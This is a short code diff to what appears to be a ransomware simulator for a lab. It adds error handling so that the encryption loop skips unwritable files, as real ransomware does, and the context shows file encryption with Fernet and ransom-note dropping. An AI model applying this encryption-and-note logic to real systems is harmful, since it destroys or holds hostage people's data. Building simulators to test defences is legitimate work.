@@ -404,7 +404,13 @@ def run_attack(root: Path, mode: str, delay: float | None = None, limit: int = 0
     for path in iter_lab_files(root):
         if path.name.endswith(EXT_LOCKED) or path.name in canaries:
             continue
-        encrypt_file(root, fernet, path, intermittent)
+        try:
+            encrypt_file(root, fernet, path, intermittent)
+        except PermissionError as exc:
+            # e.g. a file owned by another user (old root-owned canaries); real
+            # ransomware skips what it cannot write, so do the same.
+            print(f"[ransim] warning: skipped {path} ({exc.strerror})")
+            continue
         count += 1
         if path.parent not in noted:
             guard(root, path.parent / NOTE_NAME).write_text(NOTE_TEXT)
